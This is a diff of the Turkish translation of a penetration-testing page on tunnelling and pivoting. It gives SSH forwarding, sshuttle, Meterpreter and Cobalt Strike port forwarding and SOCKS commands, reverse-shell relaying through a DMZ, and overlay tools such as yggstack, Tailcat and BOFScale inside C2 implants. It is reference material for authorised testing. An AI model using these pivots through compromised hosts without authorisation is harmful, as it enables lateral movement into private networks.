@@ -1,19 +1,19 @@
-# Tünelleme ve Port Yönlendirme
+# <span class="translation-source-anchor" id="tunneling-and-port-forwarding"></span>Tünelleme ve Port Yönlendirme
 
 {{#include ../banners/hacktricks-training.md}}
 
-Yerel bir HTTP veya TCP hizmetini herkese açık bir relay üzerinden yayınlamak için [yerel hizmetleri internete açma](expose-local-to-the-internet.md) bölümüne bakın. Bu bölüm, ana makineler arasında yönlendirme ve pivot işlemlerini ele alır.
+Yerel bir HTTP veya TCP hizmetini herkese açık bir aktarıcı üzerinden yayımlamak için [yerel hizmetleri internete açma](expose-local-to-the-internet.md) bölümüne bakın. Bu bölümde ana makineler arasında yönlendirme ve sıçrama anlatılır.
 
-## Nmap ipucu
+## <span class="translation-source-anchor" id="nmap-tip"></span>Nmap ipucu
 
 > [!WARNING]
-> Nmap'in proxy desteği TCP bağlantılarıyla sınırlıdır ve ping, port veya işletim sistemi algılama taramalarını etkilemez. Tarayıcı bir SOCKS proxy'sinin arkasındaysa **host discovery'yi devre dışı bırakın** (`-Pn`) ve **TCP connect scan** kullanın (`-sT`).<sup>[[5]](#references)</sup>
+> Nmap'in proxy desteği TCP bağlantılarıyla sınırlıdır ve ping, bağlantı noktası veya işletim sistemi algılama taramalarını etkilemez. Tarayıcı bir SOCKS proxy'sinin arkasındaysa **ana bilgisayar bulmayı devre dışı bırakın** (`-Pn`) ve **TCP connect taraması** (`-sT`) kullanın.<sup>[[5]](#references)</sup>
 
 ## **Bash**
 
-**Host -> Jump -> InternalA -> InternalB**
+**Ana makine -> Sıçrama makinesi -> İçA -> İçB**
 
-Son komutta, hesap ve WinRM host'unu belirtmek için Evil-WinRM'nin `-u` ve `-i` seçenekleri kullanılır; varsayılan WinRM portu 5985'tir.<sup>[[4]](#references)</sup>
+Son komut, hesabı ve WinRM ana makinesini belirtmek için Evil-WinRM'nin `-u` ve `-i` seçeneklerini kullanır; varsayılan WinRM bağlantı noktası 5985'tir.<sup>[[4]](#references)</sup>
 
 ```bash
 # On the jump server connect the port 3333 to the 5985
@@ -33,21 +33,21 @@ evil-winrm -u username -i Jump
 
 ## **SSH**
 
-OpenSSH, X11 bağlantılarını, rastgele TCP portlarını ve Unix etki alanı soketlerini şifrelenmiş kanalı üzerinden yönlendirebilir.<sup>[[6]](#references)</sup>
+OpenSSH, X11 bağlantılarını, rastgele TCP bağlantı noktalarını ve Unix etki alanı yuvalarını şifreli kanalı üzerinden yönlendirebilir.<sup>[[6]](#references)</sup>
 
 SSH grafik bağlantısı (X)
 
-`-Y`, güvenilir X11 yönlendirmesini etkinleştirir ve `-C`, yönlendirilen veriler için sıkıştırma talep eder.<sup>[[6]](#references)</sup>
+`-Y` güvenilir X11 yönlendirmesini etkinleştirir; `-C` ise yönlendirilen verilerin sıkıştırılmasını ister.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -Y -C <user>@<ip> #-Y is less secure but faster than -X
 ```
 
-### Remote Port2Port
+### <span class="translation-source-anchor" id="remote-port2port"></span>Uzak Bağlantı Noktasından Bağlantı Noktasına
 
-SSH Server'da yeni Port aç --> Diğer port
+SSH Sunucusunda Yeni Bağlantı Noktası Aç --> Diğer bağlantı noktası
 
-Remote (`-R`) forwarding, SSH server'da dinler ve yerel tarafa bağlanır; açıkça belirtilen bind address, bu listener'a hangi arayüzlerden erişilebileceğini kontrol eder.<sup>[[6]](#references)</sup>
+Uzak (`-R`) yönlendirme, SSH sunucusunda dinleme yapar ve yerel tarafa bağlanır; açıkça belirtilen bağlama adresi, bu dinleyiciye hangi arayüzlerden erişilebileceğini belirler.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in port 10521 from everywhere
@@ -57,11 +57,11 @@ ssh -R 0.0.0.0:10521:127.0.0.1:1521 user@10.0.0.1 #Local port 1521 accessible in
 ssh -R 0.0.0.0:10521:10.0.0.1:1521 user@10.0.0.1 #Remote port 1521 accessible in port 10521 from everywhere
 ```
 
-### Port2Port
+### Bağlantı Noktasından Bağlantı Noktasına
 
-Yerel port --> Ele geçirilmiş ana bilgisayar (SSH) --> Third_box:Port
+Yerel bağlantı noktası --> Ele geçirilmiş ana makine (SSH) --> Üçüncü_makine:BağlantıNoktası
 
-Yerel (`-L`) yönlendirme istemci üzerinde dinler ve hedefe SSH sunucusu tarafından bağlanır.<sup>[[6]](#references)</sup>
+Yerel (`-L`) yönlendirme, istemcide dinleme yapar ve hedefe SSH sunucusu tarafından bağlanır.<sup>[[6]](#references)</sup>
 
 ```bash
 ssh -i ssh_key <user>@<ip_compromised> -L <attacker_port>:<ip_victim>:<remote_port> [-p <ssh_port>] [-N -f]  #This way the terminal is still in your host
@@ -69,9 +69,9 @@ ssh -i ssh_key <user>@<ip_compromised> -L <attacker_port>:<ip_victim>:<remote_po
 sudo ssh -L 631:<ip_victim>:631 -N -f -l <username> <ip_compromised>
 ```
 
-### Port2hostnet (proxychains)
+### <span class="translation-source-anchor" id="port2hostnet-proxychains"></span>Bağlantı Noktasından Ana Makine Ağına (proxychains)
 
-Yerel Port --> Ele geçirilmiş ana makine (SSH) --> Herhangi bir yer
+Yerel Bağlantı Noktası --> Ele geçirilmiş ana makine (SSH) --> Herhangi bir yer
 
 Dinamik (`-D`) yönlendirme, bağlantıların uzak taraftan açıldığı yerel bir SOCKS4/SOCKS5 dinleyicisi oluşturur.<sup>[[6]](#references)</sup>
 
@@ -79,9 +79,9 @@ Dinamik (`-D`) yönlendirme, bağlantıların uzak taraftan açıldığı yerel 
 ssh -f -N -D <attacker_port> <username>@<ip_compromised> #All sent to local port will exit through the compromised server (use as proxy)
 ```
 
-### ProxyJump ile çoklu atlama
+### <span class="translation-source-anchor" id="multi-hop-with-proxyjump"></span>ProxyJump ile çoklu atlama
 
-`-J`/`ProxyJump`, hedefe virgülle ayrılmış bir veya daha fazla atlama sunucusu üzerinden bağlanır. Yönlendirme seçenekleri yine son SSH bağlantısına aittir; bu nedenle aşağıdaki SOCKS dinleyicisi, ilk bastion'dan değil `internal-target` üzerinden hedeflere bağlanır. Böylece bir atlama sunucusunda oturum açıp orada ikinci bir SSH istemcisi başlatmak gerekmez.<sup>[[6]](#references)</sup>
+`-J`/`ProxyJump`, hedefe virgülle ayrılmış bir veya daha fazla sıçrama ana makinesi üzerinden bağlanır. Yönlendirme seçenekleri son SSH bağlantısına aittir; bu nedenle aşağıdaki SOCKS dinleyicisi hedeflere ilk ara sunucudan değil, `internal-target` üzerinden bağlanır. Bu, bir atlama ana makinesinde oturum açıp orada ikinci bir SSH istemcisi başlatma gereğini ortadan kaldırır.<sup>[[6]](#references)</sup>
 
 ```bash
 # Reach the final SSH server through two bastions
@@ -91,13 +91,13 @@ ssh -J user1@jump1:22,user2@jump2:22 user3@internal-target
 ssh -J user1@jump1,user2@jump2 -N -D 127.0.0.1:1080 user3@internal-target
 ```
 
-Jump makinelerine özgü seçenekler `~/.ssh/config` dosyasına yerleştirilmelidir; hedef için tasarlanan komut satırı yapılandırması ara makinelerde otomatik olarak uygulanmaz.<sup>[[6]](#references)</sup>
+Atlama makinelerine özgü seçenekler `~/.ssh/config` dosyasına eklenmelidir; hedef için amaçlanan komut satırı yapılandırması ara ana makinelere otomatik olarak uygulanmaz.<sup>[[6]](#references)</sup>
 
-### Reverse Port Forwarding
+### <span class="translation-source-anchor" id="reverse-port-forwarding"></span>Ters Bağlantı Noktası Yönlendirme
 
-Bu, dahili makinelerden DMZ üzerinden kendi makinenize reverse shell almak için kullanışlıdır:
+Bu yöntem, iç ağdaki ana makinelerden DMZ üzerinden kendi ana makinenize ters kabuk bağlantıları almak için kullanışlıdır:
 
-Sunucunun `GatewayPorts` ayarı, uzak yönlendirmenin loopback dışındaki adreslere bağlanıp bağlanamayacağını kontrol eder; varsayılan değeri `no`'dur.<sup>[[7]](#references)</sup>
+Sunucunun `GatewayPorts` ayarı, uzak bir yönlendirmenin loopback arabiriminin dışına bağlanıp bağlanamayacağını belirler; varsayılanı `no` değeridir.<sup>[[7]](#references)</sup>
 
 ```bash
 ssh -i dmz_key -R <dmz_internal_ip>:443:0.0.0.0:7000 root@10.129.203.111 -vN
@@ -108,9 +108,9 @@ ssh -i dmz_key -R <dmz_internal_ip>:443:0.0.0.0:7000 root@10.129.203.111 -vN
 # to be able to make ssh listen in non internal interfaces in the victim (443 in this case)
 ```
 
-### VPN Tüneli
+### <span class="translation-source-anchor" id="vpn-tunnel"></span>VPN Tüneli
 
-Bu root tabanlı örnek, her iki hostta da tunnel cihazları oluşturur. Sunucu, tun forwarding'e izin vermeli ve seçilen hesabın tun cihazına erişimi olmalıdır; burada `root` hesabını kullanmanın bir yolu `PermitRootLogin yes` ayarıdır.<sup>[[6]](#references)[[7]](#references)</sup>\
+Kök kullanıcıya dayalı bu örnek, her iki ana makinede de tünel aygıtları oluşturur. Sunucunun tun yönlendirmesine izin vermesi ve seçilen hesabın tun aygıtına erişebilmesi gerekir; burada `root` hesabını kullanmanın bir yolu `PermitRootLogin yes` ayarını yapmaktır.<sup>[[6]](#references)[[7]](#references)</sup>\
 `PermitRootLogin yes`\
 `PermitTunnel yes`
 
@@ -129,22 +129,22 @@ echo 1 > /proc/sys/net/ipv4/ip_forward
 iptables -t nat -A POSTROUTING -s 1.1.1.2 -o eth0 -j MASQUERADE
 ```
 
-İstemci tarafında yeni bir rota belirleyin
+İstemci tarafında yeni bir rota ayarlayın
 
 ```
 route add -net 10.0.0.0/16 gw 1.1.1.1
 ```
 
 > [!NOTE]
-> **Güvenlik – Terrapin Attack (CVE-2023-48795)**  
-> OpenSSH 9.6, Terrapin'in taşıma katmanının başındaki bütünlük saldırısına karşı koymak için strict-KEX uzantısını ekledi. Mümkünse her iki ucu da güncelleyin ve yalnızca sürüme bakarak yönlendirilen bir kanalın korunduğunu varsaymak yerine eski uygulamalar için üretici yönergelerini izleyin.<sup>[[8]](#references)</sup>
+> **Güvenlik – Terrapin Saldırısı (CVE-2023-48795)**  
+> OpenSSH 9.6, Terrapin'in taşıma katmanının başındaki bütünlük saldırısına karşı koymak için strict-KEX uzantısını ekledi. Mümkün olduğunda her iki eşte de güncelleme yapın ve eski uygulamalar için yalnızca sürüme bakarak yönlendirilen bir kanalın korunduğunu varsaymak yerine üretici yönergelerini izleyin.<sup>[[8]](#references)</sup>
 
 ## SSHUTTLE
 
-Bir ana bilgisayar üzerinden bir alt ağa giden tüm trafiği **ssh** ile **tunnel** edebilirsiniz.\
+Bir ana makine üzerinden bir **alt ağa** giden tüm **trafiği** **ssh** aracılığıyla **tünelleyebilirsiniz** .\
 Örneğin, 10.10.10.0/24 adresine giden tüm trafiği yönlendirmek için
 
-`sshuttle`, SSH üzerinden şeffaf proxying sağlar ve aşağıda gösterildiği gibi alt ağların seçilmesini ve özel bir SSH komutunu destekler.<sup>[[9]](#references)</sup>
+`sshuttle`, SSH üzerinden şeffaf vekil sunucu işlevi sağlar ve aşağıda gösterildiği gibi alt ağların seçilmesini ve özel bir SSH komutunun kullanılmasını destekler.<sup>[[9]](#references)</sup>
 
 ```bash
 pip install sshuttle
@@ -160,11 +160,11 @@ sshuttle -D -r user@host 10.10.10.10 0/0 --ssh-cmd 'ssh -i ./id_rsa'
 
 ## Meterpreter
 
-Metasploit'in `portfwd` özelliği yerel ve uzak yönlendirmeyi destekler. SOCKS proxy modülü ise session route'ları veya `autoroute` ile çalışacak şekilde tasarlanmıştır ve bu örneklerde varsayılan olarak 1080 portunu dinler.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
+Metasploit'in `portfwd` modülü yerel ve uzak yönlendirmeyi desteklerken SOCKS vekil sunucu modülü, oturum rotalarıyla veya `autoroute` ile çalışacak şekilde tasarlanmıştır ve bu örneklerde varsayılan olarak 1080 numaralı bağlantı noktasını dinler.<sup>[[10]](#references)[[11]](#references)[[12]](#references)</sup>
 
-### Port2Port
+### Porttan porta
 
-Yerel port --> Ele geçirilmiş host (aktif session) --> Third_box:Port
+Yerel bağlantı noktası --> Ele geçirilmiş ana makine (etkin oturum) --> Third_box:Port
 
 ```bash
 # Inside a meterpreter session
@@ -198,11 +198,11 @@ echo "socks4 127.0.0.1 1080" > /etc/proxychains.conf #Proxychains
 
 ## Cobalt Strike
 
-Cobalt Strike'ın Beacon'ı, SOCKS4a/SOCKS5 bağlantılarını bir Beacon üzerinden aktarabilir; `rportfwd` ele geçirilmiş host üzerinde bağlantı noktası bağlarken `rportfwd_local`, hedef bağlantısını Cobalt Strike istemcisinden başlatır.<sup>[[13]](#references)[[14]](#references)</sup>
+Cobalt Strike'ın Beacon'ı, SOCKS4a/SOCKS5 bağlantılarını bir Beacon üzerinden aktarabilir; `rportfwd` ele geçirilmiş ana makinede bağlantı noktası bağlarken, `rportfwd_local` hedef bağlantısını Cobalt Strike istemcisinden başlatır.<sup>[[13]](#references)[[14]](#references)</sup>
 
-### SOCKS proxy
+### <span class="translation-source-anchor" id="socks-proxy"></span>SOCKS proxy’si
 
-Beacon üzerinden trafik yönlendirmesi gereken arayüzlerde Team Server üzerinde bir bağlantı noktası açın.<sup>[[13]](#references)</sup>
+Beacon üzerinden trafiği yönlendirmesi gereken arayüzlerde Team Server üzerinde bir bağlantı noktası açın.<sup>[[13]](#references)</sup>
 
 ```bash
 beacon> socks 1080
@@ -215,34 +215,34 @@ proxychains nmap -n -Pn -sT -p445,3389,5985 10.10.17.25
 ### rPort2Port
 
 > [!WARNING]
-> Bu durumda port, Team Server'da değil Beacon host'unda açılır ve trafik Team Server'a, oradan da belirtilen host:port'a gönderilir.<sup>[[14]](#references)</sup>
+> Bu durumda **bağlantı noktası Team Server’da değil, Beacon ana bilgisayarında açılır** ve trafik Team Server’a, oradan da belirtilen ana bilgisayar:bağlantı noktasına gönderilir.<sup>[[14]](#references)</sup>
 
 ```bash
 rportfwd [bind port] [forward host] [forward port]
 rportfwd stop [bind port]
 ```
 
-Reverse-forwarding kılavuzu şu davranışları belirtir:<sup>[[14]](#references)</sup>
+Ters yönlü bağlantı noktası yönlendirme kılavuzu şu davranışı belirtir:<sup>[[14]](#references)</sup>
 
-- Beacon'ın reverse port forward özelliği, **tek tek makineler arasında relay yapmak için değil, Team Server'a trafik tünellemek için tasarlanmıştır**.
-- Trafik, P2P bağlantıları da dahil olmak üzere **Beacon'ın C2 trafiği içinde tünellenir**.
-- Yüksek portlar genellikle ayrıcalıklı port kısıtlamalarını aşar; ancak hedef işletim sisteminin politikaları ve mevcut dinleyiciler yine de geçerlidir.
+- Beacon’ın ters bağlantı noktası yönlendirmesi, **tek tek makineler arasında aktarma yapmak için değil, trafiği Team Server’a tünellemek için** tasarlanmıştır.
+- Trafik, P2P bağlantıları da dâhil olmak üzere **Beacon’ın C2 trafiği içinde tünellenir**.
+- Yüksek numaralı bağlantı noktaları genellikle ayrıcalıklı bağlantı noktası kısıtlamalarını önler; ancak hedef işletim sisteminin ilkeleri ve mevcut dinleyiciler yine de geçerlidir.
 
-### rPort2Port local
+### <span class="translation-source-anchor" id="rport2port-local"></span>Yerel rPort2Port
 
 > [!WARNING]
-> Bu durumda **port, Team Server'da değil Beacon host'unda açılır** ve **trafik Team Server'a değil Cobalt Strike istemcisine gönderilir**; oradan da belirtilen host:port'a iletilir.<sup>[[14]](#references)</sup>
+> Bu durumda **bağlantı noktası Team Server’da değil, Beacon ana bilgisayarında açılır** ve **trafik Cobalt Strike istemcisine gönderilir** (Team Server’a değil), oradan da belirtilen ana bilgisayar:bağlantı noktasına iletilir.<sup>[[14]](#references)</sup>
 
 ```bash
 rportfwd_local [bind port] [forward host] [forward port]
 rportfwd_local stop [bind port]
 ```
 
-## yggstack ile Yggdrasil userspace overlay
+## <span class="translation-source-anchor" id="yggdrasil-userspace-overlay-with-yggstack"></span>yggstack ile Yggdrasil kullanıcı alanı yer paylaşım ağı
 
-[Yggstack](https://github.com/yggdrasil-network/yggstack), TUN arayüzü veya yönetici ayrıcalıkları olmadan Yggdrasil'in şifreli IPv6 mesh ağına katılır. Overlay ağına gelen bağlantılar için yerel bir SOCKS5 listener ve her iki yönde TCP forwarding sağlar.<sup>[[64]](#references)</sup> Bir pivot, yapılandırılmış bir peer'a erişebilmelidir; operatörün endpoint'i de overlay adresine erişmek için mesh ağına katılmalıdır.<sup>[[65]](#references)</sup>
+[Yggstack](https://github.com/yggdrasil-network/yggstack), TUN arayüzü veya yönetici ayrıcalıkları olmadan Yggdrasil’in şifreli IPv6 ağına katılır. Yer paylaşım ağına bağlantılar için yerel bir SOCKS5 dinleyicisi ve her iki yönde TCP iletimi sağlar.<sup>[[64]](#references)</sup> Bir pivotun yapılandırılmış bir eşe erişebilmesi gerekir, operatör uç noktasının da yer paylaşım ağı adresine erişmek için ağa katılması gerekir.<sup>[[65]](#references)</sup>
 
-Bir yapılandırma oluşturup `Peers` bölümüne erişilebilir bir peer URI'si ekleyin, ardından SOCKS listener'ı veya uzak portu dışarı açma modunu seçin.<sup>[[64]](#references)[[65]](#references)</sup> İkinci mod, `127.0.0.1:8080` adresine bağlı bir servisi, normal Internet'te değil, düğümün Yggdrasil adresindeki `18080` portunda erişime açar. Genel bir mesh ağında diğer overlay düğümleri açığa çıkarılan servise erişebilir; bu nedenle peer bağlantısı bir erişim denetimi sınırı değildir.<sup>[[64]](#references)[[66]](#references)</sup> Aşağıdaki komutlar aynı düğümün alternatif çalıştırma biçimleridir.<sup>[[64]](#references)</sup>
+Bir yapılandırma oluşturun ve `Peers` bölümüne erişilebilir bir eş URI’si ekleyin, ardından SOCKS dinleyicisi veya uzak bağlantı noktası açığa çıkarma modunu seçin.<sup>[[64]](#references)[[65]](#references)</sup> İkinci mod, `127.0.0.1:8080` adresine bağlanmış bir hizmeti, sıradan İnternet’te değil, düğümün Yggdrasil adresindeki `18080` bağlantı noktasında erişime açar. Herkese açık bir yer paylaşım ağında diğer düğümler açığa çıkarılan hizmete erişebilir; bu nedenle eş bağlantısı bir erişim denetimi sınırı oluşturmaz.<sup>[[64]](#references)[[66]](#references)</sup> Aşağıdaki komutlar aynı düğümü çalıştırmanın alternatif yollarıdır.<sup>[[64]](#references)</sup>
 
 ```bash
 ./yggstack -genconf > yggdrasil.conf
@@ -251,15 +251,15 @@ Bir yapılandırma oluşturup `Peers` bölümüne erişilebilir bir peer URI'si 
 ./yggstack -useconffile yggdrasil.conf -remote-tcp 18080:127.0.0.1:8080
 ```
 
-Bir Go agenti, ayrı bir `yggstack` süreci başlatmak yerine userspace stack'i içine gömebilir. ESET, her başlatmada yeni bir Ed25519 kimliği oluşturan, böylece overlay IPv6 adresini değiştiren ve açıklanan node metadata'sını sınırlamak için boş `NodeInfo` ile `NodeInfoPrivacy` ayarlayan bir uygulamayı belgeledi. Mesh içindeki bir HTTPS endpoint'le iletişim kurabiliyor ve overlay adresi üzerinden yerel bir TCP listener'ı kullanıma açabiliyordu.<sup>[[64]](#references)[[67]](#references)</sup>
+Bir Go aracısı, ayrı bir `yggstack` işlemi başlatmak yerine kullanıcı alanı yığınını içine gömebilir. ESET, her başlangıçta yeni bir Ed25519 kimliği oluşturarak yer paylaşım ağındaki IPv6 adresini değiştiren ve açıklanan düğüm meta verilerini sınırlamak için `NodeInfo` değerini boş, `NodeInfoPrivacy` değerini ise etkin olarak ayarlayan bir uygulamayı belgeledi. Yer paylaşım ağı içindeki bir HTTPS uç noktasıyla iletişim kurabiliyor ve yerel bir TCP dinleyicisini yer paylaşım ağı adresi üzerinden erişime açabiliyordu.<sup>[[64]](#references)[[67]](#references)</sup>
 
-Overlay, normal bir egress görünümünde nihai hedefi gizleyebilir; ancak peer bağlantılarını veya doğrudan peer'lerin görebildiği kaynak IP'yi gizleyemez. Yggdrasil anonimlik sağlamaz.<sup>[[66]](#references)[[67]](#references)</sup> Şifreli aktarım ile anonimlik arasındaki fark için [ağ gizliliği ve anonim bağlantı](../privacy/network-privacy-and-anonymous-connectivity.md) bölümüne bakın.
+Yer paylaşım ağı, sıradan bir dışarı yönlü trafik görünümünde nihai hedefi gizleyebilir; ancak eş bağlantılarını veya doğrudan eşlerin görebildiği kaynak IP adresini gizleyemez. Yggdrasil anonimlik sağlamaz.<sup>[[66]](#references)[[67]](#references)</sup> Şifreli aktarım ile anonimlik arasındaki fark için [ağ gizliliği ve anonim bağlantı](../privacy/network-privacy-and-anonymous-connectivity.md) bölümüne bakın.
 
-## Tailcat: hesapsız userspace TCP yönlendirme
+## <span class="translation-source-anchor" id="tailcat-accountless-userspace-tcp-forwarding"></span>Tailcat: hesapsız kullanıcı alanı TCP iletimi
 
-Tailcat, Tailscale control plane'i olmadan Tailscale'in WireGuard/NAT-traversal/DERP data plane'ini kullanır. Tailscale hesabı veya yönetici ayrıcalıkları gerektirmez; host route'ları yüklemez veya DNS'i değiştirmez. [Tailscale Serve/Funnel](expose-local-to-the-internet.md#tailscale-funnel--serve) ya da süreç içi [BOFScale tailnet](#bofscale---cdn-fronted-in-process-tailnet) çözümlerinden farklı olarak sunucu, bir *tailcat adresini* farklı bir kanaldan paylaşır. İstemci, uzak node'un sunduğu bir porta erişmek için bu adresi kullanır.<sup>[[62]](#references)</sup>
+Tailcat, Tailscale’in kontrol düzlemi olmadan WireGuard/NAT geçişi/DERP veri düzlemini kullanır. Ne bir Tailscale hesabı ne de yönetici ayrıcalıkları gerektirir; ayrıca ana makine rotaları yüklemez veya DNS'i değiştirmez. [Tailscale Serve/Funnel](expose-local-to-the-internet.md#tailscale-funnel--serve) ya da süreç içi [BOFScale tailnet](#bofscale---cdn-fronted-in-process-tailnet)'in aksine, sunucu bir *tailcat adresini* bant dışı paylaşır. İstemci, uzak düğümde sunulan bir porta erişmek için bu adresi kullanır.<sup>[[62]](#references)</sup>
 
-Uzak node'da `4444` portunu zaten dinleyen bir TCP servisi varsa, orada `serve` komutunu çalıştırın ve yazdırılan adresi istemcideki `forward` komutuna verin. İkinci komut varsayılan olarak `127.0.0.1:18080` adresine bağlanır; böylece yalnızca normal TCP socket'lerini destekleyen yerel bir süreç, Tailcat trafiği uzak node'daki `4444` portuna taşırken bu loopback portuna bağlanabilir.<sup>[[62]](#references)</sup> Port numaralarının Tailcat'e özgü bir anlamı yoktur.<sup>[[62]](#references)</sup>
+Uzak düğümde `4444` numaralı portta zaten dinleyen bir TCP hizmeti için orada `serve`'ü başlatın ve yazdırılan adresi istemcideki `forward`'a iletin. İkinci komut varsayılan olarak `127.0.0.1:18080` adresine bağlanır; böylece yalnızca normal TCP soketlerini destekleyen yerel bir süreç bu geri döngü portuna bağlanabilirken Tailcat trafiğini uzak `4444` numaralı porta taşır.<sup>[[62]](#references)</sup> Port numaraları Tailcat'e özgü değildir.<sup>[[62]](#references)</sup>
 
 ```bash
 # Remote node with a service on localhost:4444
@@ -268,34 +268,34 @@ tailcat serve 4444
 tailcat forward <tc-address> 18080:4444
 ```
 
-Adres, sunucunun WireGuard public key'ini ve güncel sürümlerde varsayılan olarak bir pre-shared key'i içerir. Bunu bir kimlik bilgisi olarak değerlendirin: kısıtlanmamış bir sunucu, adresi bilen bir peer'ı kabul eder. Ephemeral adres, sunucu kapandığında çalışmayı durdurur. Kaydedilmiş bir `default` key'i, sonraki çalıştırmalarda `serve` komutunun aynı adresi kullanmasını sağlar; bu nedenle başlangıç mesajını kontrol edin ve adres açığa çıkabilecekse istemcileri `serve --allow` ile kısıtlayın.<sup>[[62]](#references)</sup>
+Adres, sunucunun WireGuard genel anahtarını ve mevcut sürümlerde varsayılan olarak önceden paylaşılan bir anahtarı içerir. Bu adresi bir kimlik bilgisi gibi değerlendirin: kısıtlamasız bir sunucu, adresi bilen bir eşin bağlantısını kabul eder. Geçici bir adres, sunucu kapatıldığında çalışmayı durdurur. Kaydedilmiş bir `default` anahtarı, yalın `serve` komutunun sonraki çalıştırmalarda kararlı bir adresi yeniden kullanmasını sağlar; bu nedenle başlangıç iletisini kontrol edin ve adres açığa çıkabilecekse istemcileri `serve --allow` ile kısıtlayın.<sup>[[62]](#references)</sup>
 
-Bağlantılar doğrudan bir UDP yolu veya DERP relay kullanabilir. Böylece özel bir C2 domain'i gerekmez, ancak ağ etkinliği ortadan kalkmaz.<sup>[[62]](#references)[[63]](#references)</sup>
+Bağlantılar doğrudan bir UDP yolu veya DERP aktarıcısı kullanabilir. Bu, özel bir C2 etki alanı gereksinimini ortadan kaldırır, ancak ağ etkinliğini görünmez kılmaz.<sup>[[62]](#references)[[63]](#references)</sup>
 
-## BOFScale - CDN önlü, süreç içi tailnet
+## <span class="translation-source-anchor" id="bofscale---cdn-fronted-in-process-tailnet"></span>BOFScale - CDN üzerinden yönlendirilen süreç içi tailnet
 
-[BOFScale](https://github.com/NetSPI/BOFscale), TUN driver'ı veya service yüklemeden, değiştirilmiş bir Tailscale overlay'ini Windows C2 implant'ı içinde çalıştırır. Üç bileşeni; asenkron bir CGo `c-shared` `tailscaled` BOF-PE, yerel API ile iletişim kuran küçük bir C++ BOF-PE ve asenkron bir `socksportfwd` TCP-to-SOCKS5 bridge'dir.<sup>[[53]](#references)[[54]](#references)</sup>
+[BOFScale](https://github.com/NetSPI/BOFscale), TUN sürücüsü veya hizmeti yüklemeden değiştirilmiş bir Tailscale yer paylaşım ağını Windows C2 implantının içinde çalıştırır. Üç bileşeni şunlardır: eşzamansız bir CGo `c-shared` `tailscaled` BOF-PE, yerel API ile iletişim kuran küçük bir C++ BOF-PE ve eşzamansız bir `socksportfwd` TCP-SOCKS5 köprüsü.<sup>[[53]](#references)[[54]](#references)</sup>
 
-### CDN uyumlu TS2021 ve DERP
+### <span class="translation-source-anchor" id="cdn-compatible-ts2021-and-derp"></span>CDN uyumlu TS2021 ve DERP
 
-Tailscale, Noise tabanlı TS2021 control channel ve DERP relay için normalde özel HTTP upgrade'leri kullanır. BOFScale bu byte stream'lerini korur, ancak bunları RFC 6455 WebSockets üzerinden taşır; böylece `Sec-WebSocket-Protocol: ts2021` veya `derp` kullanan, operatörün kontrolündeki bir Headscale/DERP origin'i, yalnızca standart WebSocket upgrade'lerini kabul eden bir CDN'in arkasında çalışabilir. Yamalanmış istemci, HTTP `500` sonrasında TS2021'i WebSockets üzerinden yeniden dener, HTTP `426` sonrasında DERP'ü yeniden dener ve DERP WebSocket dialer'ının host proxy yapılandırmasını dikkate almasını sağlar; BOF, başarısız olduğu bilinen ilk denemeyi atlamak için `TS_DEBUG_DERP_WS_CLIENT=1` ayarını yapar.<sup>[[53]](#references)[[54]](#references)</sup>
+Tailscale, Noise tabanlı TS2021 kontrol kanalı ve DERP aktarımı için normalde özel HTTP yükseltmeleri kullanır. BOFScale bu bayt akışlarını korur, ancak bunları RFC 6455 WebSocket'leri içinde `Sec-WebSocket-Protocol: ts2021` veya `derp` kullanarak taşır; böylece operatör denetimindeki bir Headscale/DERP kaynağı, yalnızca standart WebSocket yükseltmelerini kabul eden bir CDN'in arkasında bulunabilir. Yamalı istemci, HTTP `500` sonrasında TS2021'i WebSocket üzerinden yeniden dener, HTTP `426` sonrasında DERP'i yeniden dener ve DERP WebSocket arayıcısının ana makine proxy yapılandırmasına uymasını sağlar; BOF, başarısız olduğu bilinen ilk denemeyi atlamak için `TS_DEBUG_DERP_WS_CLIENT=1` ayarını yapar.<sup>[[53]](#references)[[54]](#references)</sup>
 
-CDN ve origin proxy, `/ts2021` ve `/derp` için WebSocket upgrade'lerini korumalı, `/key` isteklerini sıradan HTTP olarak iletmeli ve relay oturumları süresiz açık kalabileceğinden dahili read/write timeout'larını devre dışı bırakmalıdır. Sağlanan Headscale yapılandırması `verify_clients` seçeneğini etkinleştirir, yalnızca operatörün gömülü DERP map'ini yayımlar ve Tailscale tarafından işletilen relay'lere geri dönüşü önlemek için `derp.urls` ayarını boş bırakır.<sup>[[53]](#references)[[54]](#references)</sup>
+CDN ve kaynak proxy'si `/ts2021` ile `/derp` için WebSocket yükseltmelerini korumalı, `/key` isteklerini normal HTTP olarak iletmeli ve aktarıcı oturumları süresiz açık kalabileceğinden dahili okuma/yazma zaman aşımlarını devre dışı bırakmalıdır. Sağlanan Headscale yapılandırması `verify_clients` ayarını etkinleştirir, yalnızca operatörün gömülü DERP eşlem dosyasını yayımlar ve Tailscale tarafından işletilen aktarıcılara geri dönüşü önlemek için `derp.urls` listesini boş bırakır.<sup>[[53]](#references)[[54]](#references)</sup>
 
-### Süreç içi daemon ve adlandırılmış pipe kontrolü
+### <span class="translation-source-anchor" id="in-process-daemon-and-named-pipe-control"></span>Süreç içi arka plan programı ve adlandırılmış kanal üzerinden denetim
 
-Üzerinde değişiklik yapılmadığı sürece BOF entry point'i `tailscaled`'ı `-tun=userspace-networking`, `-state mem:` ve `-no-logs-no-support` seçenekleriyle başlatır, ardından UUID adlı bir pipe oluşturur. Go stdout/stderr çıktısını bir OS pipe üzerinden Beacon output API'sine yönlendirir; böylece daemon ve Go runtime tamamen bellekte kalır, ancak state ve log'lar bir Tailscale dizinine yazılmaz.<sup>[[53]](#references)[[54]](#references)</sup>
+Üzerine yazılmadığı sürece BOF giriş noktası, `tailscaled`'i `-tun=userspace-networking`, `-state mem:` ve `-no-logs-no-support` seçenekleriyle başlatır, ardından UUID ile adlandırılmış bir kanal oluşturur. Go stdout/stderr akışlarını bir işletim sistemi kanalı üzerinden Beacon çıktı API'sine yönlendirir; böylece arka plan programı ve Go çalışma zamanı bütünüyle bellekte kalır, ancak durum ve günlükler bir Tailscale dizinine yazılmaz.<sup>[[53]](#references)[[54]](#references)</sup>
 
